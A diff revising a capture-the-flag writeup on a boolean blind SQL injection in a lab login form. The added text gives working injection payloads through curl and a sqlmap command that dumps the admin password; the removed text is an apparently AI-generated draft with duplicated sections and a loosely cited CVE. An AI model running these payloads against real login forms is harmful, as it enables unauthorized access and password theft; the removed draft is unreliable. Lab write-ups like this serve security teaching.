@@ -1,68 +1,41 @@
 # Writeup: Blind SQLi
 
-> Generado automáticamente por IA — verificar antes de usar
+## Attack vector
 
-## Vector de Ataque
+The login form (`POST /`) builds its SQL query by concatenating `username` and `password`. SQL
+errors are hidden and the page only says `Login successful!` (200) or `Invalid username or
+password.` (401): a boolean blind SQL injection. The admin's password is the flag.
 
-Blind SQL injection via the login form.
+## Tools
 
-## Herramientas Necesarias
+- `curl`, or a short script (Python `requests`), or `sqlmap`
 
-- `sqlmap`
-- `curl`
+## Steps
 
-## Pasos
-
-### Reconnaissance
-
-Identify the login form and the potential SQL injection vulnerability.
+### 1. Confirm the injection
 
 ```bash
-curl http://target:80/
+curl -s -d "username=admin'--&password=x" http://TARGET/        # Login successful!
+curl -s -d "username=admin' AND 1=2--&password=x" http://TARGET/ # Invalid ...
 ```
 
-### Exploitation
-
-Use sqlmap to extract the password from the database.
+### 2. Ask yes/no questions about the password
 
 ```bash
-sqlmap -u http://target:80/ --data="username=admin&password=payload" --batch --dbms=sqlite
+# Length
+curl -s -d "username=admin' AND length(password)>20--&password=x" http://TARGET/
+# Character i (binary search on its code point)
+curl -s -d "username=admin' AND unicode(substr(password,1,1))>64--&password=x" http://TARGET/
 ```
 
-### Flag_capture
-
-Use the extracted password to log in and capture the flag.
+Repeat for every position (about 7 requests per character with a binary search), or let a tool do it:
 
 ```bash
-curl -X POST -d "username=admin&password=extracted_password" http://target:80/
+sqlmap -u http://TARGET/ --data "username=admin&password=x" -p username --technique=B \
+       --dbms=sqlite -T users -C password --dump --batch
 ```
-
-## CVEs Relacionados
-
-- CVE-2022-23818
 
 ## Flag
 
-`CTF{Bl1nd_SQl_1nj3ct10n}`
-
-## Writeup Detallado
-
-# Writeup: Blind SQLi
-## Introduction
-This challenge involves a blind SQL injection vulnerability in a web application. The goal is to extract the admin's password from the database and use it to log in and capture the flag.
-## Reconnaissance
-The first step is to identify the login form and the potential SQL injection vulnerability. We can do this by sending a GET request to the target URL and analyzing the response.
-```bash
-curl http://target:80/
-```
-## Exploitation
-Once we have identified the potential vulnerability, we can use sqlmap to extract the password from the database. We will use the `--data` option to specify the login form data and the `--batch` option to run sqlmap in batch mode.
-```bash
-sqlmap -u http://target:80/ --data="username=admin&password=payload" --batch --dbms=sqlite
-```
-## Flag Capture
-After extracting the password, we can use it to log in and capture the flag. We will send a POST request to the target URL with the extracted password.
-```bash
-curl -X POST -d "username=admin&password=extracted_password" http://target:80/
-```
-By following these steps, we can successfully exploit the blind SQL injection vulnerability and capture the flag.
+The flag is the admin's password. It is generated for each lab instance, so it has the form
+`CTF{Bl1nd_SQl_1nj3ct10n_<16 hex chars>}` and differs from the one other players get.
